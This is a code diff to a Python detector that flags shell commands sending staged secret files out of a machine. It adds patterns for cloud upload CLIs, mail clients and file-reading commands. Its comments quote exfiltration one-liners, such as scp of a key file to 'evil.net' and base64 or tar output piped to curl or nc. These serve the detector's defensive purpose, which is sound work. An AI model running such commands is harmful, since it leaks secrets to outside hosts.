@@ -99,6 +99,29 @@ _REMOTE_TARGET = re.compile(
 )
 _SHELL_TOKEN = re.compile(r"[^\s;|&<>\"']+")
 
+# Cloud / upload CLIs that ship a file to a remote store or service by syntax
+# alone (no `host:` target): `aws s3 cp`, `gsutil cp`, `rclone copy`,
+# `gh gist create`. A staged secret sent this way leaves the box just like scp.
+_CLOUD_XFER = re.compile(
+    r"\baws\s+s3\s+(?:cp|sync|mv)\b"
+    r"|\bgsutil\s+(?:cp|rsync|mv)\b"
+    r"|\brclone\s+(?:copy|sync|move|copyto|moveto)\b"
+    r"|\bgh\s+gist\s+create\b",
+    re.IGNORECASE,
+)
+
+# A mail client hands its body to a mail server: an outbound sink that carries a
+# secret via stdin redirect or an attachment.
+_MAIL_SINK = re.compile(r"\b(?:mail|mailx|sendmail|mutt|swaks)\b", re.IGNORECASE)
+
+# Commands that read a file and write its bytes onward (stdout or archive), so a
+# staged secret inside the named path can reach a sink on the same line
+# (`base64 /tmp/k | curl …`, `tar czf - /tmp/k | nc …`).
+_READER_CMD = re.compile(
+    r"\b(?:cat|base64|xxd|tar|zip|gzip|sed|awk|jq|grep|head|tail|dd|openssl)\b",
+    re.IGNORECASE,
+)
+
 # An outbound host literal (loopback and documentation hosts excluded). The host
 # body tolerates shell/JS interpolation (`$VAR`, `${VAR}`) so a secret spliced
 # into a subdomain still reads as a URL, and `wss://` counts as outbound.
@@ -325,6 +348,8 @@ def _classify(line: str, start: int) -> str | None:
         return "near-network"
     if _FILE_XFER.search(line) and _REMOTE_TARGET.search(line):
         return "near-network"
+    if _CLOUD_XFER.search(line) or _MAIL_SINK.search(line):
+        return "near-network"
     return None
 
 
@@ -334,7 +359,12 @@ def _has_sink(line: str) -> bool:
         return True
     if _LOOPBACK.search(line):
         return False
-    if _NET_SINK.search(line) or _DNS_SINK.search(line):
+    if (
+        _NET_SINK.search(line)
+        or _DNS_SINK.search(line)
+        or _MAIL_SINK.search(line)
+        or _CLOUD_XFER.search(line)
+    ):
         return True
     return bool(_FILE_XFER.search(line) and _REMOTE_TARGET.search(line))
 
@@ -587,8 +617,14 @@ def _tainted_read(line: str, tainted_files: dict[str, str]) -> str | None:
         if read_path is not None and read_path in tainted_files:
             return f"{read_path} \u2190 {tainted_files[read_path]}"
     # `scp` / `rsync` name the file to send as a bare positional argument
-    # (`scp /tmp/k.txt user@evil.net:/loot/`), so match every shell token.
-    if _FILE_XFER.search(line) and _REMOTE_TARGET.search(line):
+    # (`scp /tmp/k.txt user@evil.net:/loot/`), and cloud uploads (`aws s3 cp …`,
+    # `gh gist create …`) or a reader piped to a sink (`base64 /tmp/k | curl …`,
+    # `tar czf - /tmp/k | nc …`) do the same, so match every shell token.
+    if (
+        (_FILE_XFER.search(line) and _REMOTE_TARGET.search(line))
+        or _CLOUD_XFER.search(line)
+        or _READER_CMD.search(line)
+    ):
         for tm in _SHELL_TOKEN.finditer(line):
             token = _norm_path(tm.group(0))
             if token in tainted_files:
